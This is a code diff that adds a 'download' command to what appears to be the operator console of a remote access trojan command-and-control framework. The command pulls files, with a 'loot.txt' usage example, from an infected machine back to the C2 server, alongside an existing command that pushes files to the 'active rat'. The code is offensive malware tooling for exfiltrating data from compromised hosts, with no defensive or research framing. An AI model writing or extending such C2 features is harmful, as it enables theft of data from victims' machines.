@@ -627,6 +627,36 @@ class RatsMixin:
 
     # ── upload ────────────────────────────────────────────────────────────────
 
+    def do_download(self, arg):
+        """download <remote_path> <local_path>  —  Pull a file from the rat to the C2"""
+        if not self._need_rat(): return
+        try:
+            parts = shlex.split(arg)
+        except ValueError as e:
+            err(f"Parse error: {e}")
+            return
+        if len(parts) != 2:
+            err('Usage: download <remote_path> <local_path>')
+            err('       download "C:\\Users\\Public\\loot.txt" /tmp/loot.txt')
+            return
+        remote_path, local_path = parts
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_module_by_type(s, url, "download", title="Download")
+        if not module_id: return
+        info(f"Downloading  {cyan(remote_path)}  →  {cyan(local_path)}  …")
+        task_id, output = self._dispatch_task(
+            s, url, module_id,
+            {"remote_path": remote_path, "local_path": local_path},
+            timeout=120)
+        if task_id is None: return
+        if output is not None:
+            ok(output)
+        else:
+            warn(f"No response — run:  output {task_id}")
+
+    # ── upload ────────────────────────────────────────────────────────────────
+
     def do_upload(self, arg):
         """upload <local_path> <remote_path>  —  Push a file from C2 to active rat"""
         if not self._need_rat(): return
